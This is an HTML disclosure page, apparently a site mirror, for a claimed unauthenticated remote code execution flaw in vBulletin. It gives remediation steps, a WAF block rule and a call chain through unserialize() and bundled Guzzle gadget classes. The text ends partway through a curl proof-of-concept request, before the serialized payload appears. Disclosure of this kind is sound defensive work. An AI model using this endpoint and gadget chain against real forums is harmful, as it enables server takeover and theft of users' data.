@@ -1,0 +1,772 @@
+---
+layout: none
+title: Mirror of vbulletin2shell.com
+subtitle: CVE-2026-137330
+slug: vbulletin2shell
+tags: []
+---
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>vBulletin2Shell</title>
+<meta name="description" content="vBulletin2Shell: unauthenticated remote code execution in vBulletin. One POST request from a guest runs commands on the forum server.">
+<meta name="theme-color" content="#eceaea">
+<!--
+  vBulletin2Shell landing page. One file, no build step. Web fonts come from Google Fonts; the page works without them.
+  Update when the status changes:
+    1. CVE item in the sub-navbar   4. "Other vulnerabilities" table
+    2. "Remediation" (fixed versions)
+    3. "How it works" (call chain, proof of concept)
+    5. timeline dates, "Last updated" in the footer
+-->
+<script>
+  // Apply a saved theme before first paint. With no saved choice the page is light.
+  try {
+    var saved = localStorage.getItem("vb2sh-theme");
+    if (saved === "dark" || saved === "light") document.documentElement.setAttribute("data-theme", saved);
+  } catch (e) {}
+</script>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 96 96'%3E%3Crect width='96' height='96' rx='14' fill='%23007cb0'/%3E%3Cpath d='M24 16h48a10 10 0 0 1 10 10v28a10 10 0 0 1-10 10H46L30 80V64h-6a10 10 0 0 1-10-10V26a10 10 0 0 1 10-10z' fill='%23ffffff'/%3E%3Cpath d='M30 31l12 9-12 9' fill='none' stroke='%23d0051b' stroke-width='6' stroke-linecap='round' stroke-linejoin='round'/%3E%3Cpath d='M50 50h16' stroke='%23d0051b' stroke-width='6' stroke-linecap='round'/%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;600&family=Poppins:wght@400;500;600;700;800&display=swap">
+<style>
+  :root {
+    color-scheme: light;
+    --page: #eceaea;
+    --topbar: #f5f4f4;
+    --card: #ffffff;
+    --head: #f5f4f4;
+    --head-fg: #000000;
+    --line: #e4e2e2;
+    --line-2: #c7c7c8;
+    --fg: #0d1215;
+    --text: #1e2326;
+    --muted: #555555;
+    --faint: #767676;
+    --link: #007cb0;
+    --accent: #007cb0;
+    --btn: #007cb0;
+    --btn-hover: #00658f;
+    --btn-ink: #ffffff;
+    --tabbar: #e4f1f6;
+    --tab-fg: #006e9c;
+    --tab-on: #000000;
+    --tab-hover: transparent;
+    --subtab: #ffffff;
+    --subtab-fg: #000000;
+    --notice: #fcf7d7;
+    --notice-line: #e5da8e;
+    --notice-fg: #1e2326;
+    --postbit: #ffffff;
+    --code-bg: #f5f4f4;
+    --alarm: #d0051b;
+    --alarm-ink: #ffffff;
+    --alarm-soft: rgba(208, 5, 27, 0.07);
+    --warn: #8a5a00;
+    --logo: #0b4a63;
+    --radius: 0px;
+    --tab-radius: 3px;
+    --case: none;
+    --track: 0;
+    --shadow: rgba(0, 0, 0, 0.1);
+    /* the terminal is dark in both themes */
+    --term-bg: #0e1113;
+    --term-bar: #1a1d21;
+    --term-line: #2a2f36;
+    --term-text: #e4e7eb;
+    --term-ok: #7df0b0;
+    --term-dim: #8d95a1;
+    --term-red: #ff7586;
+    --sans: Poppins, "Helvetica Neue", Helvetica, Arial, sans-serif;
+    --mono: "JetBrains Mono", ui-monospace, "SF Mono", Menlo, Consolas, monospace;
+  }
+  :root[data-theme="dark"] {
+    color-scheme: dark;
+    --page: #2c2a22; --topbar: #1b1a15; --card: #000000; --head: #222222; --head-fg: #b1864f;
+    --line: #33312c; --line-2: #44443f; --fg: #f8f6f2; --text: #cfcac2; --muted: #9a9999; --faint: #857f76;
+    --link: #c8a97d; --accent: #b1864f; --btn: #432f13; --btn-hover: #34240f; --btn-ink: #f8f6f2;
+    --tabbar: #1f1d18; --tab-fg: #9c9184; --tab-on: #b1864f; --tab-hover: rgba(0, 0, 0, 0.35);
+    --subtab: #221b15; --subtab-fg: #9a9999;
+    --notice: #191513; --notice-line: #3a302a; --notice-fg: #cfcac2;
+    --postbit: #302e2d; --code-bg: #000000;
+    --alarm: #ff5c63; --alarm-ink: #1a0506; --alarm-soft: rgba(255, 92, 99, 0.14); --warn: #e0b45c;
+    --logo: #f8f6f2; --radius: 5px; --tab-radius: 0px; --case: uppercase; --track: 0.04em;
+    --shadow: rgba(0, 0, 0, 0.5);
+    --term-bg: #000000; --term-bar: #15130f; --term-line: #3a362f;
+  }
+
+  * { box-sizing: border-box; }
+  html { scroll-behavior: smooth; -webkit-text-size-adjust: 100%; }
+  body { margin: 0; background: var(--page); color: var(--text); font: 400 15px/1.65 var(--sans); }
+  a { color: var(--link); text-decoration: none; }
+  a:hover { text-decoration: underline; text-underline-offset: 0.18em; }
+  :focus-visible { outline: 2px solid var(--link); outline-offset: 2px; border-radius: 2px; }
+  ::selection { background: var(--accent); color: var(--btn-ink); }
+  code, kbd, pre { font-family: var(--mono); }
+  code { font-size: 0.88em; background: var(--code-bg); border: 1px solid var(--line); padding: 0.08em 0.36em; border-radius: 3px; overflow-wrap: anywhere; }
+  .wrap {
+    max-width: 1280px; margin-inline: auto;
+    padding-left: max(clamp(10px, 3.1vw, 40px), env(safe-area-inset-left, 0px));
+    padding-right: max(clamp(10px, 3.1vw, 40px), env(safe-area-inset-right, 0px));
+  }
+
+  /* top bar: where a forum has "Login or Sign Up" */
+  .topbar { background: var(--topbar); font-size: 12px; line-height: 1.35; }
+  .topbar .wrap { display: flex; align-items: stretch; justify-content: flex-end; gap: 12px; min-height: 32px; }
+  .topbar p { margin: 0; align-self: center; padding-block: 6px; min-width: 0; color: var(--muted); }
+  .theme-btn {
+    flex: none; display: inline-flex; align-items: center; gap: 7px; margin: 0; padding: 0 10px; min-height: 32px;
+    border: 0; border-radius: 0; background: var(--btn); color: var(--btn-ink); font: 700 12px/1 var(--sans); cursor: pointer;
+  }
+  .theme-btn:hover { background: var(--btn-hover); }
+  .theme-btn:focus-visible { outline-offset: -3px; outline-color: var(--btn-ink); }
+  .theme-btn svg { width: 14px; height: 14px; flex: none; }
+  .theme-btn[data-next="dark"] .sun, .theme-btn[data-next="light"] .moon { display: none; }
+  @media (pointer: coarse) { .theme-btn { min-height: 44px; padding-inline: 14px; } }
+
+  /* logo row */
+  .site-head { padding-block: 22px 26px; }
+  .brand { display: flex; align-items: center; gap: 12px; min-width: 0; }
+  .logo { width: 54px; height: 54px; flex: none; }
+  .logo .bubble { fill: var(--card); stroke: var(--logo); stroke-width: 6; stroke-linejoin: round; }
+  .logo .mark { fill: none; stroke: var(--alarm); stroke-width: 7; stroke-linecap: round; stroke-linejoin: round; }
+  .logo .cursor { animation: blink 1.1s steps(1) infinite; }
+  @keyframes blink { 50% { opacity: 0; } }
+  h1 { margin: 0; min-width: 0; font: 800 clamp(1.8rem, 7vw, 2.9rem)/1 var(--sans); letter-spacing: -0.035em; color: var(--logo); overflow-wrap: anywhere; }
+  h1 span { color: var(--alarm); }
+
+  /* the content card */
+  .page { background: var(--card); border-radius: var(--tab-radius) var(--tab-radius) 0 0; }
+
+  .tabbar {
+    position: sticky; top: 0; z-index: 5; display: flex; overflow-x: auto; scrollbar-width: none;
+    background: var(--tabbar); border-radius: var(--tab-radius) var(--tab-radius) 0 0;
+  }
+  .tabbar::-webkit-scrollbar { display: none; }
+  .tabbar.stuck { border-radius: 0; box-shadow: 0 1px 0 var(--line-2), 0 6px 14px var(--shadow); }
+  .tabbar a {
+    flex: none; display: inline-flex; flex-direction: column; align-items: center; padding: 0 17px;
+    font: 500 14px/36px var(--sans); color: var(--tab-fg); white-space: nowrap;
+    text-transform: var(--case); letter-spacing: var(--track);
+    border-radius: var(--tab-radius) var(--tab-radius) 0 0;
+  }
+  /* reserves the bold width, so tabs do not shift when the current one changes */
+  .tabbar a::after { content: attr(data-t); height: 0; overflow: hidden; visibility: hidden; font-weight: 700; }
+  .tabbar a:hover { background: var(--tab-hover); }
+  .tabbar a:focus-visible { outline-offset: -3px; }
+  .tabbar a.current { background: var(--card); color: var(--tab-on); font-weight: 700; text-decoration: none; }
+
+  .subtabbar {
+    list-style: none; margin: 0; padding: 7px 16px 7px 20px; display: flex; flex-wrap: wrap; gap: 2px 20px;
+    background: var(--subtab); color: var(--subtab-fg); border-bottom: 1px solid var(--line-2);
+    font: 500 12px/1.5 var(--sans); text-transform: var(--case); letter-spacing: var(--track);
+  }
+  .subtabbar .crit { color: var(--alarm); font-weight: 700; }
+
+  .crumbs { display: flex; flex-wrap: wrap; align-items: center; gap: 2px 8px; padding: 11px 16px 0; font: 500 12px/1.5 var(--sans); color: var(--fg); text-transform: var(--case); letter-spacing: var(--track); }
+  .crumbs svg { width: 16px; height: 16px; fill: currentColor; flex: none; }
+  .crumbs i { font-style: normal; color: var(--faint); }
+  .crumbs b { font-weight: 500; color: var(--faint); }
+
+  .title { padding: 18px 16px 0; }
+  .title .lede { margin: 0; font: 700 clamp(1.25rem, 3.4vw, 1.7rem)/1.3 var(--sans); color: var(--fg); text-wrap: balance; }
+  .title .desc { margin: 6px 0 0; font-size: 14px; }
+
+  /* main column + sidebar */
+  .layout { display: grid; grid-template-columns: minmax(0, 1fr); gap: 16px; padding: 16px; }
+  main, .side { display: grid; gap: 16px; align-content: start; min-width: 0; }
+  @media (min-width: 900px) {
+    .layout { grid-template-columns: minmax(0, 1fr) 304px; grid-template-rows: auto 1fr; }
+    main { grid-column: 1; grid-row: 1 / span 2; }
+    .glance { grid-column: 2; grid-row: 1; }
+    .side { grid-column: 2; grid-row: 2; }
+  }
+
+  /* module: grey header bar, bordered body */
+  .module { min-width: 0; scroll-margin-top: 50px; }
+  .module-head {
+    display: flex; flex-wrap: wrap; align-items: baseline; justify-content: space-between; gap: 0 16px;
+    padding: 8px 16px; background: var(--head); border: 1px solid var(--line);
+    border-radius: var(--radius) var(--radius) 0 0;
+  }
+  h2 { margin: 0; font: 700 16px/1.5 var(--sans); color: var(--head-fg); overflow-wrap: anywhere; }
+  .module-head span { font-size: 12px; color: var(--muted); }
+  .module-body { padding: 16px; background: var(--card); border: 1px solid var(--line); border-top: 0; border-radius: 0 0 var(--radius) var(--radius); }
+  .module-body.flush { padding: 0; overflow: hidden; }
+  .pad { padding: 16px; }
+  .module-body :where(p, ul, ol, dl, pre, h3) { margin: 0; }
+  .prose > * + *, .pad > * + * { margin-top: 1em; }
+  h3 { font: 700 15px/1.4 var(--sans); color: var(--fg); }
+  .prose h3, .pad h3 { margin-top: 1.5em; }
+  .prose h3 + *, .pad h3 + * { margin-top: 0.5em; }
+  .fine { color: var(--muted); font-size: 13px; line-height: 1.55; }
+  b, strong { color: var(--fg); }
+
+  /* cvss box */
+  .module-body.cvss { border-top: 1px solid var(--line); border-radius: var(--radius); }
+  .cvss-label { font: 600 12.5px/1.4 var(--sans); color: var(--muted); text-transform: uppercase; letter-spacing: 0.04em; }
+  .cvss-score { margin-top: 2px !important; font: 700 40px/1.1 var(--sans); color: var(--alarm); font-variant-numeric: tabular-nums; }
+  .cvss-score span { font-size: 18px; vertical-align: 0.35em; margin-left: 4px; }
+  .cvss-vec { margin-top: 8px !important; font-size: 12px; overflow-wrap: anywhere; }
+  .cvss-vec code { font-size: 1em; }
+
+  /* the guest's post */
+  .post { display: grid; grid-template-columns: 150px minmax(0, 1fr); background: var(--postbit); }
+  .userinfo { padding: 16px 12px 16px 16px; font-size: 12px; line-height: 1.6; color: var(--muted); }
+  .avatar { display: block; width: 56px; height: 56px; border-radius: 50%; }
+  .avatar circle.bg { fill: var(--head); stroke: var(--line-2); }
+  .avatar .who { fill: var(--faint); }
+  .uname { display: block; margin-top: 8px; font-size: 14px; font-weight: 700; color: var(--fg); }
+  .userinfo dl { margin: 8px 0 0; display: grid; grid-template-columns: auto 1fr; gap: 0 6px; }
+  .userinfo dt::after { content: ":"; }
+  .userinfo dd { margin: 0; color: var(--text); }
+  .post-content { min-width: 0; padding: 16px; display: grid; gap: 12px; border-left: 1px solid var(--line); }
+  @media (max-width: 640px) {
+    .post { grid-template-columns: minmax(0, 1fr); }
+    .userinfo { display: flex; flex-wrap: wrap; align-items: center; gap: 2px 10px; padding: 12px 16px; }
+    .avatar { width: 36px; height: 36px; }
+    .uname { margin-top: 0; }
+    .userinfo dl { margin: 0; display: flex; flex-wrap: wrap; gap: 0 5px; flex-basis: 100%; }
+    .userinfo dd { margin-right: 8px; }
+    .post-content { border-left: 0; border-top: 1px solid var(--line); }
+  }
+
+  /* terminal */
+  .term { background: var(--term-bg); border: 1px solid var(--term-line); border-radius: 4px; overflow: hidden; }
+  .term-bar { display: flex; align-items: center; gap: 7px; padding: 8px 12px; background: var(--term-bar); font: 12px/1.3 var(--mono); color: var(--term-dim); }
+  .term-bar i { width: 10px; height: 10px; border-radius: 50%; background: var(--term-line); flex: none; }
+  .term-bar i:first-child { background: var(--term-red); }
+  .term-bar span { margin-left: 6px; min-width: 0; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+  .term-body {
+    height: 320px; overflow-y: auto; padding: 14px 16px; cursor: text;
+    font: 13.5px/1.6 var(--mono); color: var(--term-text);
+    white-space: pre-wrap; overflow-wrap: anywhere;
+  }
+  .term-body .ok { color: var(--term-ok); }
+  .term-body .err { color: var(--term-red); }
+  .term-body .dim { color: var(--term-dim); }
+  .term-line { display: flex; }
+  .term-line label { color: var(--term-ok); white-space: pre; }
+  .term-line input { flex: 1; min-width: 0; background: transparent; border: 0; outline: 0; padding: 0; color: inherit; font: inherit; caret-color: var(--term-ok); }
+  .term:focus-within { border-color: var(--term-ok); }
+  @media (max-width: 640px) {
+    .term-body { height: 290px; font-size: 12.5px; padding: 12px; }
+    .term-line { font-size: 16px; }
+  }
+
+
+  /* table, set like a forum directory */
+  .table-scroll { overflow-x: auto; }
+  table { width: 100%; min-width: 480px; border-collapse: collapse; font-size: 14px; }
+  th, td { text-align: left; padding: 10px 16px; border-bottom: 1px solid var(--line); vertical-align: top; }
+  th { background: var(--head); font-weight: 700; color: var(--fg); }
+  .st { display: inline-block; font: 700 12px/1 var(--sans); padding: 5px 8px; border: 1px solid transparent; border-radius: 3px; white-space: nowrap; }
+  .st.vuln { background: var(--alarm); color: var(--alarm-ink); }
+  .st.unk { color: var(--warn); border-color: currentColor; }
+  .redact { display: inline-block; max-width: 100%; height: 0.95em; vertical-align: -0.12em; background: var(--fg); border-radius: 2px; }
+  .sr { position: absolute; width: 1px; height: 1px; overflow: hidden; clip: rect(0 0 0 0); white-space: nowrap; }
+  .st.ok { color: var(--accent); border-color: currentColor; }
+  .cve { display: block; margin-top: 4px; font: 12px/1.4 var(--mono); color: var(--muted); }
+  .byline { display: flex; align-items: center; flex-wrap: wrap; gap: 12px; }
+  .social { display: inline-flex; gap: 6px; }
+  .social a { display: inline-flex; padding: 4px; border-radius: 4px; color: var(--muted); }
+  .social a:hover { color: var(--fg); text-decoration: none; }
+  .social a:focus-visible { outline: 2px solid var(--link); outline-offset: 1px; }
+  .social svg { width: 18px; height: 18px; fill: currentColor; }
+  .st.sev-c { background: #d0051b; color: #fff; }
+  .st.sev-h { background: #e8590c; color: #fff; }
+  .st.sev-m { background: #f5c400; color: #1e2326; }
+  @media (max-width: 520px) {
+    table { min-width: 0; font-size: 13px; }
+    th, td { padding: 10px; }
+    th:first-child, td:first-child { padding-left: 16px; }
+  }
+  .codeblock { overflow-x: auto; padding: 12px 14px; background: var(--code-bg); color: var(--fg); border: 1px solid var(--line); border-radius: 3px; font-size: 13px; line-height: 1.5; }
+  .codeblock code { background: none; border: 0; padding: 0; font-size: 1em; overflow-wrap: normal; }
+  /* curl PoC highlighting: command, flags, URL, quoted values, field names, the payload field */
+  .codeblock .hc { color: var(--fg); font-weight: 600; }
+  .codeblock .hf { color: var(--warn); }
+  .codeblock .hu { color: var(--link); }
+  .codeblock .hv { color: var(--muted); }
+  .codeblock .hk { color: var(--fg); }
+  .codeblock .hp { color: var(--alarm); font-weight: 600; }
+
+  /* call chain, drawn like a stack trace */
+  .trace { list-style: none; padding: 0; border: 1px solid var(--line); border-radius: 3px; overflow: hidden; font: 13.5px/1.5 var(--mono); }
+  .trace li { display: grid; grid-template-columns: 3ch minmax(0, 1fr) minmax(0, 1.25fr); gap: 2px 16px; align-items: baseline; padding: 11px 16px; border-top: 1px solid var(--line); }
+  .trace li:first-child { border-top: 0; }
+  .trace .n { color: var(--muted); }
+  .trace .f { font-weight: 600; color: var(--fg); overflow-wrap: anywhere; }
+  .trace .d { font: 13.5px/1.5 var(--sans); color: var(--muted); }
+  .trace li.hit { background: var(--alarm-soft); }
+  .trace li.hit .f { color: var(--alarm); }
+  .redact { display: inline-block; height: 1.05em; max-width: 100%; vertical-align: -0.2em; background: var(--fg); border-radius: 2px; }
+  .tag { font: 700 11px/1 var(--sans); color: var(--muted); border: 1px solid var(--line-2); border-radius: 3px; padding: 0.3em 0.5em; margin-left: 6px; white-space: nowrap; }
+  @media (max-width: 600px) {
+    .trace li { grid-template-columns: 3ch minmax(0, 1fr); }
+    .trace .d { grid-column: 2; }
+  }
+  .withheld { display: flex; flex-wrap: wrap; justify-content: space-between; gap: 4px 16px; padding: 11px 14px; background: var(--head); border: 1px solid var(--line); border-radius: 3px; font-size: 13px; line-height: 1.5; }
+  .withheld span { color: var(--muted); }
+
+  /* payload explainer */
+  .payload { margin-top: 1em; border: 1px solid var(--line); border-radius: 3px; }
+  .payload summary { padding: 10px 14px; cursor: pointer; font: 600 14px/1.4 var(--sans); color: var(--fg); }
+  .payload summary:hover { color: var(--link); }
+  .payload[open] summary { border-bottom: 1px solid var(--line); }
+  .payload > :not(summary) { margin: 12px 14px 0; }
+  .payload > :last-child { margin-bottom: 14px; }
+  .payload ul { padding-left: 1.3em; }
+  .payload li + li { margin-top: 0.4em; }
+
+  /* remediation */
+  .todo { padding-left: 1.3em; }
+  .todo li + li { margin-top: 0.5em; }
+
+  /* timeline */
+  .timeline { list-style: none; margin: 0 0 0 5px; padding: 0; border-left: 2px solid var(--line-2); }
+  .timeline li { position: relative; display: grid; gap: 1px; padding: 0 0 16px 18px; font-size: 13.5px; line-height: 1.5; }
+  .timeline li:last-child { padding-bottom: 0; }
+  .timeline li::before { content: ""; position: absolute; left: -7px; top: 0.3em; width: 12px; height: 12px; border-radius: 50%; background: var(--accent); }
+  .timeline .when { font-weight: 700; font-size: 12.5px; color: var(--fg); font-variant-numeric: tabular-nums; }
+
+  /* footer: link bar inside the card, small print below it */
+  .foot { display: flex; justify-content: flex-end; padding: 14px 24px; border-top: 1px solid var(--line-2); border-bottom: 1px solid var(--line-2); }
+  .foot a { font: 500 14px/2 var(--sans); color: var(--fg); }
+  .smallprint { padding-block: 22px 44px; text-align: center; font-size: 12px; line-height: 1.6; color: var(--text); }
+  .smallprint p { margin: 0 auto; max-width: 78ch; }
+  .smallprint p + p { margin-top: 8px; }
+
+  @media (prefers-reduced-motion: reduce) {
+    html { scroll-behavior: auto; }
+    .logo .cursor { animation: none; }
+  }
+</style>
+</head>
+<body id="top">
+
+<div class="topbar">
+  <div class="wrap">
+    <button class="theme-btn" id="theme-toggle" type="button" data-next="dark" hidden>
+      <svg class="moon" viewBox="0 0 16 16" aria-hidden="true"><path fill="currentColor" d="M6.2 1.2a6.9 6.9 0 1 0 8.6 8.6A5.6 5.6 0 0 1 6.2 1.2z"/></svg>
+      <svg class="sun" viewBox="0 0 16 16" aria-hidden="true"><circle cx="8" cy="8" r="3.2" fill="currentColor"/><path fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" d="M8 .9v2M8 13.1v2M.9 8h2M13.1 8h2M3 3l1.4 1.4M11.6 11.6 13 13M3 13l1.4-1.4M11.6 4.4 13 3"/></svg>
+      <span>Dark theme</span>
+    </button>
+  </div>
+</div>
+
+<header class="site-head wrap">
+  <div class="brand">
+    <svg class="logo" viewBox="0 0 96 96" role="img" aria-label="vBulletin2Shell logo: a forum speech bubble with a shell prompt inside">
+      <path class="bubble" d="M24 16h48a10 10 0 0 1 10 10v28a10 10 0 0 1-10 10H46L30 80V64h-6a10 10 0 0 1-10-10V26a10 10 0 0 1 10-10z"/>
+      <path class="mark" d="M30 31l12 9-12 9"/>
+      <path class="mark cursor" d="M50 50h16"/>
+    </svg>
+    <h1>vBulletin<span>2</span>Shell</h1>
+  </div>
+</header>
+
+<div class="wrap">
+<div class="page">
+
+  <nav class="tabbar" id="tabbar" aria-label="Sections">
+    <a href="#demo" data-t="Demo" class="current">Demo</a>
+    <a href="#what" data-t="Overview">Overview</a>
+    <a href="#fix" data-t="Remediation">Remediation</a>
+    <a href="#how" data-t="Details">Details</a>
+    <a href="#others" data-t="Other findings">Other findings</a>
+    <a href="#timeline" data-t="Timeline" data-side>Timeline</a>
+  </nav>
+
+  <ul class="subtabbar" aria-label="Identifiers">
+    <li>CVE-2026-137330</li>
+    <li>CWE-502</li>
+    <li class="crit">CVSS 3.1: 9.8 Critical</li>
+  </ul>
+
+  <nav class="crumbs" aria-label="Breadcrumb">
+    <svg viewBox="0 0 16 16" role="img" aria-label="Home"><path d="M8 1.5 1 7.6h2V14h3.7V9.8h2.6V14H13V7.6h2z"/></svg>
+    <i aria-hidden="true">&rsaquo;</i><span>Forum</span>
+    <i aria-hidden="true">&rsaquo;</i><span>Security Announcements</span>
+    <i aria-hidden="true">&rsaquo;</i><b>vBulletin2Shell</b>
+  </nav>
+
+  <div class="title">
+    <p class="lede">Unauthenticated RCE via PHP Insecure Deserialization</p>
+    <p class="desc">No account needed. One request.</p>
+  </div>
+
+  <div class="layout">
+
+    <aside class="module glance" aria-label="CVSS score">
+      <div class="module-body cvss">
+        <p class="cvss-label">CVSS 3.1</p>
+        <p class="cvss-score">9.8 <span>Critical</span></p>
+        <p class="cvss-vec"><code>AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H</code></p>
+      </div>
+    </aside>
+
+    <main>
+
+      <section id="about" class="module">
+        <div class="module-head"><h2>What is vBulletin?</h2></div>
+        <div class="module-body">
+          <div class="prose">
+            <p><a href="https://www.vbulletin.com/en/about-us" rel="noopener">vBulletin</a> is forum and community software. In their own words, it is the world leader in forum and community publishing software and serves over 40,000 online communities.</p>
+          </div>
+        </div>
+      </section>
+
+      <section id="demo" class="module">
+        <div class="module-head"><h2>Proof of concept, run as a guest</h2><span>Simulated output</span></div>
+        <div class="module-body flush">
+          <article class="post">
+            <aside class="userinfo" aria-label="Poster">
+              <svg class="avatar" viewBox="0 0 56 56" aria-hidden="true"><circle class="bg" cx="28" cy="28" r="27.5"/><circle class="who" cx="28" cy="22" r="9"/><path class="who" d="M10.5 46.5C12 37.5 19 33.5 28 33.5s16 4 17.5 13A27.4 27.4 0 0 1 28 55.5a27.4 27.4 0 0 1-17.5-9z"/></svg>
+              <b class="uname">Guest</b>
+              <span>Unregistered</span>
+              <dl>
+                <dt>Join Date</dt><dd>n/a</dd>
+                <dt>Posts</dt><dd>0</dd>
+                <dt>Logged in</dt><dd>No</dd>
+              </dl>
+            </aside>
+            <div class="post-content">
+              <div class="term">
+                <div class="term-bar"><i></i><i></i><i></i><span>guest@forum.example.com (simulated)</span></div>
+                <div class="term-body" id="term"><div>$ uv run vbulletin2shell.py https://forum.example.com shell</div><div class="dim">[*] pseudo-shell (one request per command, no state)</div><div class="dim"># Type help for the simulated commands</div><div class="term-line" id="term-row"><label for="term-in">vb2sh$ </label><input id="term-in" type="text" autocomplete="off" autocapitalize="off" autocorrect="off" spellcheck="false" enterkeyhint="send"></div></div>
+              </div>
+              <p class="fine">The shell above is a simulation. Nothing you type leaves this page. Try <code>id</code>, <code>ls</code> or <code>help</code>.</p>
+            </div>
+          </article>
+        </div>
+      </section>
+
+      <section id="what" class="module">
+        <div class="module-head"><h2>Overview</h2></div>
+        <div class="module-body">
+          <div class="prose">
+            <p>vBulletin2Shell is an unauthenticated remote code execution vulnerability in vBulletin, the forum software. A visitor who is not logged in sends one POST request, and the server runs any PHP function or operating system command they choose, as the web server user. The output comes back in the same response.</p>
+            <p>The root cause is a PHP object injection (CWE-502). A value from the request reaches PHP's <code>unserialize()</code> with no class restriction, and classes that ship with vBulletin turn the injected object into code execution.</p>
+            <p>The web server user can read the forum's configuration file, and through it the database: private messages, email addresses and password hashes.</p>
+          </div>
+        </div>
+      </section>
+
+      <section id="fix" class="module">
+        <div class="module-head"><h2>Remediation</h2></div>
+        <div class="module-body flush">
+          <div class="pad">
+            <p>vBulletin has published a <a href="https://forum.vbulletin.com/forum/vbulletin-announcements/vbulletin-announcements_aa/4513670-security-patch-released-for-self-hosted-vbulletin-6-2-4-6-2-3-and-6-2-2" rel="noopener">patch note</a>. The patch makes <code>unserialize()</code> refuse all objects, which breaks the attack.</p>
+            <p>Fixed versions:</p>
+            <ul>
+              <li>vBulletin 6.2.4 Patch Level 1</li>
+              <li>vBulletin 6.2.3 Patch Level 1</li>
+              <li>vBulletin 6.2.2 Patch Level 1</li>
+            </ul>
+            <p>vBulletin Cloud is already safe. vBulletin patches it automatically, so Cloud admins don't need to do anything.</p>
+            <h3>How to fix</h3>
+            <ol class="todo">
+              <li>On 6.2.4, 6.2.3 or 6.2.2, download the patch for your version from <a href="https://members.vbulletin.com/patches.php" rel="noopener">members.vbulletin.com/patches.php</a> and upload its files to your server. On an older version, upgrade to 6.2.4 Patch Level 1.</li>
+              <li>If you can't patch straight away, use a WAF to block <code>POST</code> requests to <code>/ajax/render/contententry_editor</code>. vBulletin also accepts the route as a <code>routestring</code> parameter, so block <code>routestring=ajax/render/contententry_editor</code> in the query string and the body too.</li>
+            </ol>
+            <h3>Check your version</h3>
+            <p>View the source of your forum's home page and look for the generator tag. It shows the version without the patch level.</p>
+            <pre class="codeblock"><code>&lt;meta name="generator" content="vBulletin 6.2.1" /&gt;</code></pre>
+          </div>
+        </div>
+      </section>
+
+      <section id="how" class="module">
+        <div class="module-head"><h2>Technical details</h2></div>
+        <div class="module-body">
+          <div class="pad" style="padding:0">
+            <p>The call chain, in order. Paths are relative to vBulletin's <code>upload/</code> folder.</p>
+            <ol class="trace">
+              <li><span class="n">#0</span><span class="f">Guest</span><span class="d">Sends one POST request. No session.</span></li>
+              <li><span class="n">#1</span><span class="f">POST /ajax/render/contententry_editor</span><span class="d">Guests can render almost any template, and the POST fields become its variables.</span></li>
+              <li><span class="n">#2</span><span class="f">bbcode::parseWysiwyg()</span><span class="d">The template hands <code>conversation[rawtext]</code> and <code>conversation[attachments]</code> to the BBCode parser. The text <code>[ATTACH=CONFIG]n1[/ATTACH]</code> makes it read the <code>settings</code> of fake attachment 1.</span></li>
+              <li class="hit"><span class="n">#3</span><span class="f">unserialize()</span><span class="d">Runs on <code>settings</code> with no class restriction, in <code>includes/vb5/template/bbcode.php</code>. This is the root cause.</span></li>
+              <li><span class="n">#4</span><span class="f">FileCookieJar::__destruct() &rarr; PumpStream::__toString() &rarr; HandlerStack::resolve()</span><span class="d">Guzzle classes bundled with vBulletin. A first object, <code>vB_Mail_Transport_PhpMailer_Smtp</code>, makes the autoloader load Guzzle. <code>resolve()</code> then calls any chain of PHP functions on an attacker-chosen string.</span></li>
+              <li><span class="n">#5</span><span class="f">shell_exec("id")</span><span class="d">Runs as the web server user. The output is base64-encoded into an error message (<code>Undefined constant "…"</code>) that comes back in the JSON response.</span></li>
+            </ol>
+            <h3>Proof of concept</h3>
+            <p>A guest sends this one request, and the server runs the command <code>id</code>. Most fields just set up the template from step #1. The last one, <code>settings</code>, is the payload: a serialized PHP object, URL-encoded.</p>
+            <pre class="codeblock"><code><span class="hc">curl</span> <span class="hf">-s</span> <span class="hu">https://forum.example.com/ajax/render/contententry_editor</span> <span class="hv">\</span>
+  <span class="hf">-H</span> <span class="hv">&#x27;<span class="hk">X-Requested-With</span>: XMLHttpRequest&#x27;</span> <span class="hv">\</span>
+  <span class="hf">--data</span> <span class="hv">&#x27;<span class="hk">editPost</span>=1&#x27;</span> <span class="hv">\</span>
+  <span class="hf">--data-urlencode</span> <span class="hv">&#x27;<span class="hk">conversation[rawtext]</span>=[ATTACH=CONFIG]n1[/ATTACH]&#x27;</span> <span class="hv">\</span>
+  <span class="hf">--data</span> <span class="hv">&#x27;<span class="hk">conversation[attachments][0][nodeid]</span>=1&#x27;</span> <span class="hv">\</span>
